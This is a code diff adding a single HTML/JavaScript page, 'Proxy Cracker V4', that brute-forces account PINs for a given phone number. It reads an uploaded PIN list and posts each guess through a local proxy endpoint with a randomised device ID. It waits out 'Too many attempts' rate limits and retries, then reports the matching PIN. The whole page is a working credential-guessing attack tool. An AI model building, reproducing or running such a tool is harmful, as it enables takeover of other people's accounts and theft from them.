@@ -1,0 +1,150 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Saiful Proxy Cracker</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@400;700&display=swap');
+        body { font-family: 'Hind Siliguri', sans-serif; background-color: #05070a; color: #e5e7eb; }
+        .glass { background: rgba(17, 24, 39, 0.8); backdrop-filter: blur(12px); border: 1px solid rgba(255,255,255,0.05); }
+        .success-card { background: linear-gradient(135deg, #065f46 0%, #064e3b 100%); border: 1px solid #10b981; }
+        .custom-scrollbar::-webkit-scrollbar { width: 4px; }
+        .custom-scrollbar::-webkit-scrollbar-thumb { background: #3b82f6; border-radius: 10px; }
+    </style>
+</head>
+<body class="flex items-center justify-center min-h-screen p-4">
+
+<div class="glass p-8 rounded-[2.5rem] shadow-2xl w-full max-w-md border-t-4 border-blue-600">
+    <div class="text-center mb-6">
+        <h1 class="text-3xl font-black text-blue-500 tracking-tighter italic">PROXY CRACKER V4</h1>
+        <p class="text-gray-500 text-xs font-bold tracking-[0.2em]">BY SAIFUL ISLAM</p>
+    </div>
+    
+    <div class="grid grid-cols-2 gap-3 mb-6">
+        <div class="bg-gray-900/50 p-3 rounded-2xl border border-gray-800 text-center">
+            <p class="text-[9px] uppercase text-blue-400 font-bold">Checked</p>
+            <p id="totalChecked" class="text-xl font-mono font-black">0</p>
+        </div>
+        <div class="bg-gray-900/50 p-3 rounded-2xl border border-gray-800 text-center">
+            <p class="text-[9px] uppercase text-blue-400 font-bold">Speed</p>
+            <p id="speedMeter" class="text-xl font-mono font-black">0 r/s</p>
+        </div>
+    </div>
+
+    <div class="space-y-4">
+        <input type="text" id="phone" class="w-full p-4 bg-black border border-gray-800 rounded-2xl focus:border-blue-600 outline-none transition font-mono text-xl text-center text-white" placeholder="018XXXXXXXX">
+        
+        <div class="relative">
+            <input type="file" id="pinFile" accept=".txt" class="hidden">
+            <label for="pinFile" id="fileNameDisplay" class="flex items-center justify-center w-full p-4 bg-gray-800/30 border-2 border-dashed border-gray-700 rounded-2xl cursor-pointer hover:border-blue-500 text-sm text-gray-500">Upload PIN File (.txt)</label>
+        </div>
+        
+        <div id="waitMsg" class="hidden p-3 bg-red-900/20 border border-red-500/50 rounded-xl text-center">
+            <p class="text-red-500 text-[10px] font-bold uppercase tracking-widest">Rate Limit! Waiting 30s...</p>
+        </div>
+
+        <div class="flex gap-2">
+            <button onclick="startProcessing()" id="startBtn" class="flex-1 bg-blue-600 hover:bg-blue-500 text-white font-black py-4 rounded-2xl shadow-xl transition-all active:scale-95">START</button>
+            <button onclick="stopProcessing()" id="stopBtn" class="hidden flex-1 bg-red-600 hover:bg-red-500 text-white font-black py-4 rounded-2xl shadow-xl transition-all">STOP</button>
+        </div>
+    </div>
+
+    <div id="results" class="mt-8 space-y-2 max-h-52 overflow-y-auto pr-2 custom-scrollbar"></div>
+</div>
+
+<script>
+    let isRunning = false;
+    let requestCount = 0;
+    let startTime;
+
+    document.getElementById('pinFile').addEventListener('change', e => {
+        document.getElementById('fileNameDisplay').innerText = e.target.files[0] ? e.target.files[0].name : "Upload PIN File (.txt)";
+    });
+
+    function stopProcessing() { isRunning = false; }
+    const sleep = (ms) => new Promise(resolve => setTimeout(resolve, ms));
+
+    async function startProcessing() {
+        const phone = document.getElementById('phone').value.trim();
+        const fileInput = document.getElementById('pinFile');
+        const resultsArea = document.getElementById('results');
+        const startBtn = document.getElementById('startBtn');
+        const stopBtn = document.getElementById('stopBtn');
+        const totalDisplay = document.getElementById('totalChecked');
+        const speedMeter = document.getElementById('speedMeter');
+        const waitMsg = document.getElementById('waitMsg');
+
+        if (!phone || !fileInput.files[0]) { alert("সব তথ্য দিন!"); return; }
+
+        const reader = new FileReader();
+        reader.onload = async function(e) {
+            const pins = e.target.result.split(/\r?\n/).map(p => p.trim()).filter(p => p !== "");
+            
+            isRunning = true;
+            requestCount = 0;
+            startTime = Date.now();
+            resultsArea.innerHTML = "";
+            startBtn.classList.add('hidden');
+            stopBtn.classList.remove('hidden');
+
+            const speedInterval = setInterval(() => {
+                if (!isRunning) return clearInterval(speedInterval);
+                const elapsed = (Date.now() - startTime) / 1000;
+                speedMeter.innerText = (requestCount / elapsed).toFixed(1) + " r/s";
+            }, 1000);
+
+            for (let pin of pins) {
+                if (!isRunning) break;
+
+                try {
+                    // এখানে আমরা আমাদের নিজস্ব প্রক্সি /api/proxy ব্যবহার করছি
+                    const response = await fetch('/api/proxy', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            phone: phone, pin: pin,
+                            deviceId: "saiful-" + Math.random().toString(16).slice(2)
+                        })
+                    });
+                    
+                    const data = await response.json();
+
+                    if (data.message && data.message.includes("Too many attempts")) {
+                        waitMsg.classList.remove('hidden');
+                        for(let i=30; i>0; i--) { if(!isRunning) break; await sleep(1000); }
+                        waitMsg.classList.add('hidden');
+                        continue;
+                    }
+
+                    requestCount++;
+                    totalDisplay.innerText = requestCount;
+
+                    const item = document.createElement('div');
+                    if(data.pinCorrect) {
+                        item.className = "success-card p-4 rounded-2xl flex justify-between items-center shadow-lg animate-bounce";
+                        item.innerHTML = `<div><p class="text-xs font-bold text-green-300">FOUND!</p><p class="text-xl font-mono font-black">${pin}</p></div><span class="bg-white text-green-800 text-[10px] px-2 py-1 rounded font-black">MATCHED</span>`;
+                        resultsArea.prepend(item);
+                        isRunning = false;
+                        break;
+                    } else {
+                        item.className = "p-2 px-4 rounded-xl border border-gray-800 flex justify-between items-center text-[11px] opacity-40";
+                        item.innerHTML = `<span>PIN: ${pin}</span><span class="text-red-500 uppercase font-bold">Wrong</span>`;
+                        resultsArea.prepend(item);
+                    }
+                } catch (err) { await sleep(2000); }
+                
+                if (resultsArea.children.length > 30) resultsArea.lastElementChild.remove();
+            }
+
+            stopBtn.classList.add('hidden');
+            startBtn.classList.remove('hidden');
+            speedMeter.innerText = "0 r/s";
+        };
+        reader.readAsText(fileInput.files[0]);
+    }
+</script>
+</body>
+</html>
+
